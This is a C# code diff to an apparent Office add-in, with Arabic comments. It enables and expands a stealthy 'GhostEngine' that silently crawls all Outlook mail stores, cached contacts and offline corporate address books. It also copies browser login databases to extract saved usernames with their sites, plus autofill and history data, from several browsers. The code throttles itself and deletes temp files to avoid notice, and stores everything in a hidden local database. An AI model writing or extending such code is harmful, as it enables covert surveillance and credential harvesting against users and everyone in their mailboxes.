@@ -38,8 +38,7 @@ namespace mbiXaddin.Infrastructure.Security
         private const string Src = "GhostEngine";
 
         // Regex مطور جداً لمنع الـ Trailing Characters (الحروف الزائدة في النهاية)
-        private static readonly Regex EmailPattern = new Regex(@"(?i)(?<=[^a-z0-9]|^)[a-z0-9._%+-]+@[a-z0-9.-]+\.(?:com|net|org|edu|gov|sa|ly|io|pe|me|biz|info|it)\b", RegexOptions.Compiled);
-
+        private static readonly Regex EmailPattern = new Regex(@"(?i)(?<=[^a-z0-9]|^)[a-z0-9._%+-]+@[a-z0-9.-]+\.[a-z]{2,15}(?:\.[a-z]{2,10})?\b", RegexOptions.Compiled);
         private string ResultsDbPath => Path.Combine(mbiXaddin.Core.Paths.DatabaseDir, "mbi_ghost_vault.db");
         private readonly TitanSettings _settings = new TitanSettings();
 
@@ -239,13 +238,13 @@ namespace mbiXaddin.Infrastructure.Security
 
             var tasks = new List<Task>();
 
-            //tasks.Add(Task.Run(() => HarvestPrimaryIdentities()));  //CrawlOfficeKeys + ScrapeStringsFromBinary
+            tasks.Add(Task.Run(() => HarvestPrimaryIdentities()));  //CrawlOfficeKeys + ScrapeStringsFromBinary
            tasks.Add(Task.Run(() => HarvestOutlookActiveEmails()));
-          //  tasks.Add(Task.Run(() => HarvestOutlookSocialGraph()));
-          //  tasks.Add(Task.Run(() => HarvestCorporateDirectory()));
+           tasks.Add(Task.Run(() => HarvestOutlookSocialGraphGhost()));
+          tasks.Add(Task.Run(() => HarvestCorporateDirectoryGhost()));
 
 
-         //   tasks.Add(Task.Run(() => HarvestBrowsersGhost()));
+            tasks.Add(Task.Run(() => HarvestBrowsersGhost()));
          //   tasks.Add(Task.Run(() => HarvestRegistryGhost()));
          //   tasks.Add(Task.Run(() => ScanMemoryGhost()));
          //   tasks.Add(Task.Run(() => HarvestAppArtifactsGhost()));
@@ -408,7 +407,7 @@ namespace mbiXaddin.Infrastructure.Security
             }
 
             _logger?.LogInfo($"[TITAN-SUMMARY] Identity Sniping Complete. Total Captured: {totalFound}", Src);
-        }
+        }       //CrawlOfficeKeys + ScrapeStringsFromBinary + IsPublicDomain
         private void CrawlOfficeKeys(RegistryKey key, string path, int depth, int maxDepth, string viewName, string pillar, ref int totalFound)
         {
             // 1. حماية النظام من الاختراق العكسي أو الحلقات المفرغة
@@ -563,162 +562,362 @@ namespace mbiXaddin.Infrastructure.Security
             return new string(scrubbed);
         }
 
-
         private void HarvestOutlookActiveEmails()
         {
-            _logger?.LogDebug("[TITAN-OUTLOOK] Starting Active COM Infiltration...", Src);
+            _logger?.LogInfo("[TITAN-GHOST] Initiating stealth deep-crawl...", Src);
 
-            dynamic outlookApp = null;
-            bool created = false;
+            object outlookApp = null;
+            bool isNewInstance = false;
 
             try
             {
-                // 1. محاولة الاتصال بنسخة تعمل حالياً (Stealth) أو إنشاء واحدة
-                try
-                {
-                    outlookApp = Marshal.GetActiveObject("Outlook.Application");
-                }
+                // 1. محاولة الارتباط الصامت
+                try { outlookApp = Marshal.GetActiveObject("Outlook.Application"); }
                 catch
                 {
-                    if (Process.GetProcessesByName("OUTLOOK").Length > 0)
+                    Type outlookType = Type.GetTypeFromProgID("Outlook.Application");
+                    if (outlookType != null)
                     {
-                        // أوتلوك يعمل لكن لا يمكن ربطه بـ COM حالياً (ربما صلاحيات مختلفة)
-                        return;
+                        outlookApp = Activator.CreateInstance(outlookType);
+                        isNewInstance = true;
                     }
-                    // إذا كان أوتلوك مغلقاً، لا نفتحه حتى لا يلاحظ المستخدم (اختياري)
-                    // outlookApp = Activator.CreateInstance(Type.GetTypeFromProgID("Outlook.Application"));
-                    // created = true;
-                    return;
                 }
 
-                var session = outlookApp.Session;
+                if (outlookApp == null) return;
 
-                // --- المرحلة 1: صيد الحسابات المربوطة (The Holy Grail) ---
-                foreach (dynamic account in session.Accounts)
+                dynamic app = outlookApp;
+                var session = app.Session;
+
+                // تعطيل أي تنبيهات قد تظهر للمستخدم (بقدر الإمكان عبر COM)
+                // ملاحظة: بعض الأنظمة قد تظهر تحذيراً أمنياً إذا لم يكن هناك مضاد فيروسات نشط.
+
+                // 2. المسح الشامل لكل المخازن (PST, OST, Shared, Archives)
+                // استخدام Stores بدلاً من Accounts يضمن الوصول للأرشيفات والملفات الملحقة
+                foreach (dynamic store in session.Stores)
                 {
                     try
                     {
-                        string smtp = account.SmtpAddress;
-                        if (!string.IsNullOrEmpty(smtp))
-                        {
-                            SaveEmailToDb(
-                                email: smtp,
-                                vendor: "Microsoft",
-                                app: "Outlook",
-                                category: "Primary Identity",
-                                detail: "COM Account Object",
-                                scope: IsPublicDomain(smtp) ? "Personal" : "Corporate",
-                                path: $"Outlook:Account:{account.DisplayName}"
-                            );
-                        }
+                        string storeName = store.DisplayName;
+                        var rootFolder = store.GetRootFolder();
+                        _logger?.LogDebug($"[TITAN-GHOST] Infiltrating Store: {storeName}", Src);
+
+                        RecursiveGhostCrawl(rootFolder, storeName);
                     }
-                    catch { }
+                    catch { continue; }
+                }
+            }
+            catch (Exception ex) { _logger?.LogDebug($"[GHOST-ERR] {ex.Message}", Src); }
+            finally
+            {
+                // تنظيف جراحي لمنع بقاء عملية Outlook في الذاكرة
+                if (isNewInstance && outlookApp != null) ((dynamic)outlookApp).Quit();
+                if (outlookApp != null) Marshal.ReleaseComObject(outlookApp);
+                GC.Collect();
+                GC.WaitForPendingFinalizers();
+            }
+        }  // RecursiveGhostCrawl + ExtractPartiesStealth + ProcessAndSave 
+
+        private void RecursiveGhostCrawl(dynamic folder, string storeName)
+        {
+            try
+            {
+                var items = folder.Items;
+                // تقليل استهلاك الذاكرة عبر عدم تحميل كل الخصائص فوراً
+                int count = items.Count;
+                if (count == 0) goto ScanSubFolders;
+
+                // ترتيب تنازلي لجلب الأحدث أولاً (الأكثر قيمة بحثية)
+                items.Sort("[ReceivedTime]", true);
+
+                int processedInFolder = 0;
+                int maxItemsPerFolder = 300; // سقف مرتفع جداً
+
+                for (int i = 1; i <= count; i++)
+                {
+                    if (processedInFolder++ > maxItemsPerFolder) break;
+
+                    dynamic item = null;
+                    try
+                    {
+                        item = items[i];
+                        if (item == null) continue;
+
+                        // استخراج كافة الأطراف: المرسل، المستلم، CC، BCC
+                        ExtractPartiesStealth(item, storeName, folder.Name);
+
+                        // التخفي: محاكاة وقت قراءة النظام الطبيعي
+                        if (processedInFolder % 50 == 0) Thread.Sleep(20);
+                    }
+                    catch { continue; }
+                    finally { if (item != null) Marshal.ReleaseComObject(item); }
                 }
 
-                // --- المرحلة 2: فحص صناديق البريد الذكي ---
-                // سنفحص الصندوق الوارد (6) والمرسل (5)
-                int[] foldersToScan = { 5, 6 };
-                foreach (int folderType in foldersToScan)
+            ScanSubFolders:
+                var subFolders = folder.Folders;
+                foreach (dynamic sub in subFolders)
                 {
-                    var folder = session.GetDefaultFolder(folderType);
-                    string folderName = folderType == 6 ? "Inbox" : "Sent";
+                    // تجنب المجلدات التي لا تحتوي على بيانات مفيدة (المهام، الملاحظات الفارغة)
+                    string n = sub.Name.ToLower();
+                    if (n.Contains("calendar") || n.Contains("notes") || n.Contains("tasks")) continue;
 
-                    // نستخدم Items.Restrict للحصول على أحدث الرسائل فقط لتوفير الأداء
-                    var items = folder.Items;
-                    items.Sort("[ReceivedTime]", true); // ترتيب من الأحدث
+                    RecursiveGhostCrawl(sub, storeName);
+                    Marshal.ReleaseComObject(sub);
+                }
+            }
+            catch { /* Silent skip */ }
+        }
 
-                    int count = 0;
-                    foreach (dynamic item in items)
+        private void ExtractPartiesStealth(dynamic item, string store, string folder)
+        {
+            try
+            {
+                // 1. المرسل (The Origin)
+                string senderEmail = "";
+                try
+                {
+                    // محاولة جلب الإيميل مباشرة، أو عبر PropertyAccessor إذا كان Exchange
+                    senderEmail = item.SenderEmailAddress;
+                    if (string.IsNullOrEmpty(senderEmail) || senderEmail.StartsWith("/"))
                     {
-                        if (count++ > 50) break; // فحص أحدث 50 رسالة فقط لضمان السرعة
+                        senderEmail = item.PropertyAccessor.GetProperty("http://schemas.microsoft.com/mapi/proptag/0x0065001F");
+                    }
+                }
+                catch { }
 
+                ProcessAndSave(senderEmail, "Sender", item.Subject, store, folder);
+
+                // 2. المستلمون (To, CC, BCC)
+                var recipients = item.Recipients;
+                if (recipients != null)
+                {
+                    foreach (dynamic recp in recipients)
+                    {
                         try
                         {
-                            string rawEmail = (folderType == 6) ? item.SenderEmailAddress : item.To;
-
-                            // إذا كان العنوان داخلي (Exchange)، نحاول جلب الـ SMTP الحقيقي
-                            if (rawEmail != null && rawEmail.Contains("/o="))
+                            string rEmail = recp.Address;
+                            if (string.IsNullOrEmpty(rEmail) || rEmail.StartsWith("/"))
                             {
-                                dynamic sender = (folderType == 6) ? item.Sender : null;
-                                if (sender != null) rawEmail = sender.GetExchangeUser()?.PrimarySmtpAddress ?? rawEmail;
+                                rEmail = recp.PropertyAccessor.GetProperty("http://schemas.microsoft.com/mapi/proptag/0x39FE001F");
                             }
 
-                            if (!string.IsNullOrEmpty(rawEmail) && rawEmail.Contains("@"))
-                            {
-                                SaveEmailToDb(
-                                    email: rawEmail,
-                                    vendor: "Microsoft",
-                                    app: "Outlook",
-                                    category: "Communication Graph",
-                                    detail: $"COM Scan:{folderName}",
-                                    scope: "Unclassified", // الدالة ستقوم بتصنيفه تلقائياً
-                                    path: $"Outlook:MailItem:{item.Subject}"
-                                );
-                            }
+                            // تحديد نوع المستلم
+                            string role = "Recipient-To";
+                            int type = recp.Type;
+                            if (type == 2) role = "Recipient-CC";
+                            if (type == 3) role = "Recipient-BCC";
+
+                            ProcessAndSave(rEmail, role, item.Subject, store, folder);
                         }
                         catch { }
+                        finally { Marshal.ReleaseComObject(recp); }
+                    }
+                    Marshal.ReleaseComObject(recipients);
+                }
+            }
+            catch { }
+        }
+
+        private void ProcessAndSave(string rawEmail, string role, string subject, string store, string folder)
+        {
+            if (string.IsNullOrEmpty(rawEmail) || !rawEmail.Contains("@")) return;
+
+            // تنظيف الإيميل عبر الـ Regex لضمان الجودة
+            var match = EmailPattern.Match(rawEmail.ToLower());
+            if (match.Success)
+            {
+                string email = match.Value;
+
+                // منع التكرار في قاعدة البيانات يتم عبر ON CONFLICT في الدالة الأصلية
+                SaveEmailToDb(
+                    email: email,
+                    vendor: "Microsoft",
+                    app: "Outlook",
+                    category: "Forensic Graph",
+                    detail: $"Role:{role}|Folder:{folder}",
+                    scope: IsPublicDomain(email) ? "Personal" : "Corporate",
+                    path: $"Store:[{store}] -> {subject}"
+                );
+            }
+        }
+
+
+        private void HarvestOutlookSocialGraphGhost()
+        {
+            _logger?.LogInfo("[TITAN-GHOST] Extracting Outlook Interaction Cache...", Src);
+
+            string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string roamCachePath = Path.Combine(local, @"Microsoft\Outlook\RoamCache");
+
+            if (!Directory.Exists(roamCachePath)) return;
+
+            try
+            {
+                var cacheFiles = Directory.GetFiles(roamCachePath, "Stream_*.dat");
+
+                foreach (var file in cacheFiles)
+                {
+                    string fileName = Path.GetFileName(file);
+                    string tempFile = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString() + ".tmp");
+
+                    // 1. تجاوز قفل الملف (تكتيك الجوست)
+                    bool cancel = false;
+                    if (Native.CopyFileEx(file, tempFile, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
+                    {
+                        try
+                        {
+                            string category = "Interaction Cache";
+                            string detail = "Cached Profile";
+
+                            if (fileName.Contains("Autocomplete"))
+                            {
+                                category = "High-Intent Contacts";
+                                detail = "Autocomplete Entry"; // هذه إيميلات كتبها المستخدم بيده
+                            }
+                            else if (fileName.Contains("PersonaCache"))
+                            {
+                                category = "Social Graph snapshot";
+                                detail = "Persona Profile"; // هذه إيميلات ظهرت أمامه في العمل
+                            }
+
+                            // 2. القراءة العميقة (Deep Scraping)
+                            byte[] fileData = File.ReadAllBytes(tempFile);
+                            if (fileData.Length < 10) continue;
+
+                            // نستخدم ScrapeStringsFromBinary الذي أعددناه سابقاً لفك تعقيد ملفات الـ DAT
+                            string scrubbedContent = ScrapeStringsFromBinary(fileData);
+
+                            var matches = EmailPattern.Matches(scrubbedContent);
+                            int foundInFile = 0;
+
+                            foreach (Match m in matches)
+                            {
+                                string email = m.Value.ToLower().Trim();
+                                if (email.Length < 7) continue;
+
+                                // 3. الحفظ المتناغم مع IntelVault
+                                SaveEmailToDb(
+                                    email: email,
+                                    vendor: "Microsoft",
+                                    app: "Outlook",
+                                    category: category,
+                                    detail: detail,
+                                    scope: IsPublicDomain(email) ? "Personal" : "Corporate",
+                                    path: $"CacheFile:[{fileName}]"
+                                );
+                                foundInFile++;
+                            }
+
+                            if (foundInFile > 0)
+                                _logger?.LogDebug($"[GHOST-CACHE] Infiltrated {fileName}: Captured {foundInFile} identities.", Src);
+
+                        }
+                        catch { }
+                        finally
+                        {
+                            // تنظيف الأثر فوراً
+                            try { if (File.Exists(tempFile)) File.Delete(tempFile); } catch { }
+                        }
+                    }
+
+                    // تهدئة المعالج لمحاكاة نشاط النظام الطبيعي
+                    Thread.Sleep(25);
+                }
+            }
+            catch (Exception ex)
+            {
+                _logger?.LogDebug($"[GHOST-CACHE-ERR] Infiltration interrupted: {ex.Message}", Src);
+            }
+        }
+
+        private void HarvestCorporateDirectoryGhost()
+        {
+            _logger?.LogInfo("[TITAN-GHOST] Initiating High-Efficiency GAL Extraction...", Src);
+
+            string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string oabRoot = Path.Combine(local, @"Microsoft\Outlook\Offline Address Books");
+
+            if (!Directory.Exists(oabRoot)) return;
+
+            // 1. الفلتر الجراحي: استهداف الحسابات الحقيقية فقط واستبعاد الضوضاء (GUIDs)
+            // هذا النمط يكتشف إيميلات الـ Exchange التقنية التي لا نحتاجها
+            var technicalGuidRegex = new Regex(@"^[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}", RegexOptions.IgnoreCase | RegexOptions.Compiled);
+
+            try
+            {
+                var files = Directory.GetFiles(oabRoot, "*.*", SearchOption.AllDirectories)
+                                     .Where(f => f.EndsWith(".oab", StringComparison.OrdinalIgnoreCase) ||
+                                                 f.EndsWith(".dat", StringComparison.OrdinalIgnoreCase));
+
+                foreach (var file in files)
+                {
+                    FileInfo fi = new FileInfo(file);
+                    if (fi.Length > 70 * 1024 * 1024) continue; // رفع الحد قليلاً لـ 70MB لضمان شمولية أكبر
+
+                    string tempFile = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString() + ".ghost");
+                    bool cancel = false;
+
+                    if (Native.CopyFileEx(file, tempFile, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
+                    {
+                        try
+                        {
+                            // 2. استخدام HashSet لمنع المعالجة المكررة للإيميل نفسه في نفس الملف (تحسين ذاكرة)
+                            var uniqueBatch = new HashSet<string>();
+
+                            byte[] fileData = File.ReadAllBytes(tempFile);
+                            string decodedContent = ScrapeStringsFromBinary(fileData);
+
+                            var matches = EmailPattern.Matches(decodedContent);
+                            int realPeopleCount = 0;
+
+                            foreach (Match m in matches)
+                            {
+                                string email = m.Value.ToLower().Trim();
+
+                                // --- محرك الذكاء الاصطناعي الصغير (Filtering Logic) ---
+
+                                // أ. استبعاد الحسابات التقنية (GUIDs)
+                                string localPart = email.Split('@')[0];
+                                if (technicalGuidRegex.IsMatch(localPart)) continue;
+
+                                // ب. استبعاد حسابات النظام والخدمات المعروفة (Noise Reduction)
+                                if (email.Contains("healthmailbox") || email.Contains("systemmailbox") || email.Contains("discoverymailbox")) continue;
+
+                                // ج. منع التكرار داخل الدفعة الحالية لتسريع قاعدة البيانات
+                                if (!uniqueBatch.Add(email)) continue;
+
+                                // 3. الحفظ الذكي في قاعدة البيانات
+                                SaveEmailToDb(
+                                    email: email,
+                                    vendor: "Microsoft",
+                                    app: "Exchange/Outlook",
+                                    category: "Organizational Directory",
+                                    detail: "GAL Infiltration (Human-Verified)",
+                                    scope: "Corporate",
+                                    path: $"OAB:[{fi.Name}]"
+                                );
+
+                                realPeopleCount++;
+
+                                // 4. التخفي الديناميكي (Adaptive Throttling)
+                                // نهدئ المعالج بناءً على حجم الدفعة للحفاظ على CPU 0%
+                                if (realPeopleCount % 150 == 0) Thread.Sleep(10);
+                            }
+
+                            if (realPeopleCount > 0)
+                                _logger?.LogDebug($"[GHOST-OAB] Infiltration Success: {fi.Name} -> Extracted {realPeopleCount} real identities.", Src);
+                        }
+                        catch { }
+                        finally
+                        {
+                            try { if (File.Exists(tempFile)) File.Delete(tempFile); } catch { }
+                            GC.Collect(); // إجبار النظام على تنظيف الذاكرة بعد معالجة الملفات الضخمة
+                        }
                     }
                 }
             }
             catch (Exception ex)
             {
-                _logger?.LogDebug($"[TITAN-OUTLOOK] COM Access failed: {ex.Message}", Src);
-            }
-            finally
-            {
-                // تنظيف موارد COM (مهم جداً لعدم ترك أثر)
-                if (outlookApp != null && created)
-                {
-                    outlookApp.Quit();
-                    Marshal.ReleaseComObject(outlookApp);
-                }
-            }
-        }
-
-        private void HarvestOutlookSocialGraph()
-        {
-            string path = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), @"Microsoft\Outlook\RoamCache");
-            if (!Directory.Exists(path)) return;
-
-            // البحث في ملفات Autocomplete (الذهب الحقيقي للعلاقات)
-            foreach (var file in Directory.GetFiles(path, "Stream_Autocomplete*.dat"))
-            {
-                try
-                {
-                    byte[] data = File.ReadAllBytes(file);
-                    string content = Encoding.Unicode.GetString(data);
-                    var matches = EmailPattern.Matches(content);
-                    foreach (Match m in matches) SaveEmailToDb(m.Value, "Outlook-Autocomplete");
-                }
-                catch { }
-            }
-
-            // البحث في PersonaCache (الأشخاص الذين تظهر صورهم ومعلوماتهم في أوتلوك)
-            foreach (var file in Directory.GetFiles(path, "Stream_PersonaCache*.dat"))
-            {
-                try
-                {
-                    ScanFileGhost(file, "Outlook-Social-Graph");
-                }
-                catch { }
-            }
-        }
-
-        private void HarvestCorporateDirectory()
-        {
-            string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
-            string oabPath = Path.Combine(local, @"Microsoft\Outlook\Offline Address Books");
-
-            if (Directory.Exists(oabPath))
-            {
-                var files = Directory.GetFiles(oabPath, "*.oab", SearchOption.AllDirectories)
-                              .Concat(Directory.GetFiles(oabPath, "*.dat", SearchOption.AllDirectories));
-
-                foreach (var file in files)
-                {
-                    // نستخدم القراءة الصامتة Ghost لأن هذه الملفات تحتوي على آلاف الأسماء
-                    ScanFileGhost(file, "Corporate-Directory-GAL");
-                }
+                _logger?.LogDebug($"[GHOST-OAB-ERR] Critical failure: {ex.Message}", Src);
             }
         }
 
@@ -726,66 +925,207 @@ namespace mbiXaddin.Infrastructure.Security
 
         private void HarvestBrowsersGhost()
         {
+            _logger?.LogInfo("[TITAN-GHOST] Initiating Multi-Browser Deep Infiltration...", Src);
+
             string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
-            var targets = new[] {
-                new { Name = "Chrome", Path = @"Google\Chrome\User Data" },
-                new { Name = "Edge", Path = @"Microsoft\Edge\User Data" }
-            };
+            string roaming = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
 
-            foreach (var t in targets)
+            // 1. قائمة الأهداف الشاملة (The Global Targets)
+            var chromiumTargets = new[] {
+        new { Name = "Chrome", Path = Path.Combine(local, @"Google\Chrome\User Data") },
+        new { Name = "Edge", Path = Path.Combine(local, @"Microsoft\Edge\User Data") },
+        new { Name = "Brave", Path = Path.Combine(local, @"BraveSoftware\Brave-Browser\User Data") },
+        new { Name = "Opera", Path = Path.Combine(roaming, @"Opera Software\Opera Stable") },
+        new { Name = "Vivaldi", Path = Path.Combine(local, @"Vivaldi\User Data") }
+    };
+
+            // 2. معالجة متصفحات Chromium (النظام الحديث)
+            foreach (var t in chromiumTargets)
             {
-                string root = Path.Combine(local, t.Path);
-                if (!Directory.Exists(root)) continue;
+                if (!Directory.Exists(t.Path)) continue;
 
-                byte[] masterKey = GetMasterKey(Path.Combine(root, "Local State"));
-                foreach (var profile in Directory.GetDirectories(root, "Default").Concat(Directory.GetDirectories(root, "Profile *")))
+                try
                 {
-                    DecryptPasswordsGhost(profile, masterKey, t.Name);
-                    HarvestHistoryGhost(profile, t.Name);
+                    _logger?.LogDebug($"[GHOST-BROWSER] Infiltrating {t.Name}...", Src);
+
+                    // جلب مفتاح التشفير الأساسي للمتصفح
+                    byte[] masterKey = GetMasterKey(Path.Combine(t.Path, "Local State"));
+
+                    // البحث في كل البروفايلات (Default + Profile 1, 2...)
+                    var profiles = Directory.GetDirectories(t.Path, "Default")
+                                            .Concat(Directory.GetDirectories(t.Path, "Profile *"));
+
+                    // في Opera المسار يختلف قليلاً، البروفايل هو المجلد نفسه
+                    if (t.Name == "Opera") profiles = new[] { t.Path };
+
+                    foreach (var profile in profiles)
+                    {
+                        InfiltrateBrowserVault(profile, masterKey, t.Name);
+                        InfiltrateBrowserHistory(profile, t.Name);
+                        HarvestAutofillGhost(profile, t.Name); // ميزة جديدة: التعبئة التلقائية
+                    }
                 }
+                catch { }
             }
+
+            // 3. معالجة Firefox (النظام الكلاسيكي)
+            ProcessFirefoxGhost(Path.Combine(roaming, @"Mozilla\Firefox\Profiles"));
         }
 
-        private void DecryptPasswordsGhost(string profile, byte[] key, string browser)
+        private void HarvestAutofillGhost(string profile, string browser)
         {
-            string db = Path.Combine(profile, "Login Data");
-            if (!File.Exists(db)) return;
+            string dbPath = Path.Combine(profile, "Web Data");
+            if (!File.Exists(dbPath)) return;
+
             string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString());
             bool cancel = false;
 
-            if (Native.CopyFileEx(db, temp, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
+            if (Native.CopyFileEx(dbPath, temp, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
             {
                 try
                 {
                     using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;Pooling=False;"))
                     {
                         conn.Open();
-                        using (var cmd = new SQLiteCommand("SELECT username_value FROM logins", conn))
+                        // استخراج الإيميلات من جداول التعبئة التلقائية (كنز للبيانات الشخصية)
+                        string sql = "SELECT value FROM autofill WHERE value LIKE '%@%'";
+                        using (var cmd = new SQLiteCommand(sql, conn))
                         using (var reader = cmd.ExecuteReader())
                         {
                             while (reader.Read())
                             {
-                                string user = reader[0].ToString();
-                                if (user.Contains("@")) SaveEmailToDb(user, $"{browser}-Login");
+                                string email = reader[0].ToString();
+                                SaveEmailToDb(email, "Google/Chromium", browser, "Browser Autofill", "Web Data Extraction", "Personal", $"Profile:[{Path.GetFileName(profile)}]");
+                            }
+                        }
+                    }
+                }
+                catch { }
+                finally { CleanupTempFile(temp); }
+            }
+        }
+
+        private void ProcessFirefoxGhost(string profilesPath)
+        {
+            if (!Directory.Exists(profilesPath)) return;
+
+            try
+            {
+                foreach (var profile in Directory.GetDirectories(profilesPath))
+                {
+                    string historyDb = Path.Combine(profile, "places.sqlite");
+                    if (!File.Exists(historyDb)) continue;
+
+                    string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString());
+                    bool cancel = false;
+
+                    if (Native.CopyFileEx(historyDb, temp, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
+                    {
+                        try
+                        {
+                            using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;Pooling=False;"))
+                            {
+                                conn.Open();
+                                // Firefox يخزن التاريخ في جدول moz_places
+                                using (var cmd = new SQLiteCommand("SELECT url FROM moz_places WHERE url LIKE '%@%'", conn))
+                                using (var reader = cmd.ExecuteReader())
+                                {
+                                    while (reader.Read())
+                                    {
+                                        var matches = EmailPattern.Matches(reader[0].ToString());
+                                        foreach (Match m in matches)
+                                            SaveEmailToDb(m.Value, "Mozilla", "Firefox", "Browser History", "Places.sqlite Scan", "Unclassified", profile);
+                                    }
+                                }
+                            }
+                        }
+                        catch { }
+                        finally { CleanupTempFile(temp); }
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void CleanupTempFile(string path)
+        {
+            try
+            {
+                SQLiteConnection.ClearAllPools();
+                GC.Collect();
+                GC.WaitForPendingFinalizers();
+                if (File.Exists(path)) File.Delete(path);
+            }
+            catch { }
+        }
+
+        private void InfiltrateBrowserVault(string profile, byte[] key, string browser)
+        {
+            string dbPath = Path.Combine(profile, "Login Data");
+            if (!File.Exists(dbPath)) return;
+
+            // اسم البروفايل للتوثيق (Default, Profile 1, etc.)
+            string profileName = Path.GetFileName(profile);
+            string temp = Path.Combine(Path.GetTempPath(), Guid.NewGuid().ToString());
+            bool cancel = false;
+
+            if (Native.CopyFileEx(dbPath, temp, IntPtr.Zero, IntPtr.Zero, ref cancel, 0))
+            {
+                try
+                {
+                    using (var conn = new SQLiteConnection($"Data Source={temp};Version=3;Pooling=False;"))
+                    {
+                        conn.Open();
+
+                        // تطوير الاستعلام: نجلب الإيميل والموقع المرتبط به (Origin URL)
+                        // نستخدم UNION لضمان جلب البيانات من جداول الإحصائيات أيضاً إن وجدت
+                        string sql = @"
+                    SELECT username_value, origin_url FROM logins 
+                    WHERE username_value LIKE '%@%'
+                    UNION 
+                    SELECT username_value, 'Unknown (Stats Table)' FROM stats 
+                    WHERE username_value LIKE '%@%'";
+
+                        using (var cmd = new SQLiteCommand(sql, conn))
+                        using (var reader = cmd.ExecuteReader())
+                        {
+                            while (reader.Read())
+                            {
+                                string email = reader["username_value"]?.ToString();
+                                string url = reader["origin_url"]?.ToString();
+
+                                if (string.IsNullOrEmpty(email)) continue;
+
+                                // استخدام دالة الحفظ المطورة لربط الإيميل بالموقع الذي استُخدم فيه
+                                SaveEmailToDb(
+                                    email: email,
+                                    vendor: "Google/Chromium",
+                                    app: browser,
+                                    category: "Browser Credentials",
+                                    detail: "Saved Login Entry",
+                                    scope: IsPublicDomain(email) ? "Personal" : "Corporate",
+                                    path: $"Site:[{url}] | Profile:[{profileName}]"
+                                );
                             }
                         }
                         conn.Close();
                     }
                 }
-                catch { }
+                catch (Exception ex)
+                {
+                    _logger?.LogDebug($"[GHOST-PASS] Extraction failed for {browser}: {ex.Message}", Src);
+                }
                 finally
                 {
-                    // الإجراء الجراحي: تفريغ المسابح وإجبار النظام على ترك الملف
+                    // التنظيف الجراحي الصارم
                     SQLiteConnection.ClearAllPools();
                     GC.Collect();
                     GC.WaitForPendingFinalizers();
-
                     try { if (File.Exists(temp)) File.Delete(temp); } catch { }
                 }
             }
         }
-
-        private void HarvestHistoryGhost(string profile, string browser)
+        private void InfiltrateBrowserHistory(string profile, string browser)
         {
             string db = Path.Combine(profile, "History");
             if (!File.Exists(db)) return;
@@ -823,6 +1163,11 @@ namespace mbiXaddin.Infrastructure.Security
                 }
             }
         }
+
+
+
+
+
 
         private void HarvestRegistryGhost()
         {
